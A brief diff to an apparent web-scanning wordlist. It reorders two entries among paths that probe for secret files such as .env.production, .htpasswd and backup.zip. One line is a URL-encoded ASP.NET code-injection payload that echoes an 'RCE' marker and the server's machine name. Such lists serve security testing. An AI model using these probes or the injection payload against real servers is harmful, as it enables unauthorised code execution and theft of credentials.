@@ -26,8 +26,8 @@ SDK
 webLanguage
 login.asp
 :%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20r=HttpContext.Current.Response%E2%80%A8r.Write(%E2%80%9CNEMESIIS-R%E2%80%9D)%E2%80%A8r.Write(%E2%80%9CCE:%E2%80%9D)%E2%80%A8r.Write(System.Environment.MachineName)%E2%80%A8r.Headers(%E2%80%9CX-NemesIIS%E2%80%9D)=%E2%80%9C7a970db6%E2%80%9D%E2%80%A8r.Flush%E2%80%A8r.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'7a970db6
-web
 adminformLogout
+web
 phpinfo
 .env.production
 .env.php
@@ -336,6 +336,7 @@ backup.zip
 etc
 modules
 %00.env
+Dr0v
 api:80
 config.yml
 login.cgi
@@ -343,7 +344,6 @@ manager
 vpn
 .env.default
 .htpasswd
-Dr0v
 panel
 s3
 wp-json
